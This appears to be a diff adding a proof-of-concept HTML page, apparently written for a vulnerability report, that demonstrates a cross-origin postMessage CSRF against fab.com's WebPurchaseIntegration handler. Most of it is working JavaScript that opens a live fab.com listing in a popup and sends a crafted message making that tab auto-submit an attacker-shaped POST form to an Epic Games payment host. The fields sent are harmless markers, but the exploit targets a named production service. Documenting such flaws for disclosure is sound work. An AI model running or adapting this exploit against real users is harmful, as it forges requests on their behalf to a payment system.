@@ -1,0 +1,52 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>postMessage CSRF PoC — fab.com WebPurchaseIntegration</title>
+<style>body{font:14px/1.5 monospace;padding:20px;max-width:900px}button{font-size:16px;padding:10px 18px}pre{background:#111;color:#0f0;padding:12px;white-space:pre-wrap}</style>
+<h1>postMessage CSRF PoC — www.fab.com <code>epicPurchase.adyenRedirectFormSubmit</code></h1>
+<p>This page is on a <b>foreign origin</b> (<code id="o"></code>). It opens the public, signed-out fab.com
+listing page in a popup and posts a message to it. fab.com's <code>WebPurchaseIntegration.js</code>
+message handler has <b>no <code>event.origin</code> check</b>; it validates only the
+<code>action</code> URL against
+<code>/^https:\/\/(www\.)?payment-((website-(ci|stage|prod|pci|lt))|gamedev)\.ol\.epicgames\.(com|net)\//</code>
+and then builds and auto-submits a form with attacker-chosen <code>method</code> and hidden fields
+to that Epic payment host.</p>
+<button id="go">Run the PoC</button>
+<pre id="log">idle</pre>
+<script>
+const out = document.getElementById('log');
+const log = (...a) => { out.textContent += '\n' + a.map(String).join(' '); };
+document.getElementById('o').textContent = location.origin;
+
+const FAB = 'https://www.fab.com/listings/b22d62ef-e2cc-482e-a907-628fc81394ee';
+const ACTION = 'https://payment-website-pci.ol.epicgames.com/postmessage-poc-from-foreign-origin';
+
+let w = null;
+document.getElementById('go').addEventListener('click', () => {
+  out.textContent = 'running';
+  log('attacker origin:', location.origin);
+  w = window.open(FAB, 'fabvictim');
+  log('window.open returned:', !!w, '| popup.location is cross-origin:', (()=>{try{void w.location.href;return 'READABLE?!';}catch(e){return 'blocked (expected)';}})());
+
+  // Wait for the lazily-loaded WebPurchaseIntegration chunk to register its message handler.
+  setTimeout(() => {
+    const msg = {
+      message: {
+        name: 'epicPurchase.adyenRedirectFormSubmit',
+        data: {
+          method: 'POST',
+          action: ACTION,
+          body: [
+            { key: 'poc', value: 'cross-origin-postmessage' },
+            { key: 'proof', value: location.origin }
+          ]
+        }
+      }
+    };
+    log('posting message to fab.com popup from', location.origin);
+    w.postMessage(msg, '*');
+    log('posted at', new Date().toISOString());
+    log('the fab.com tab should now auto-submit a form POST to', ACTION);
+  }, 6000);
+});
+</script>
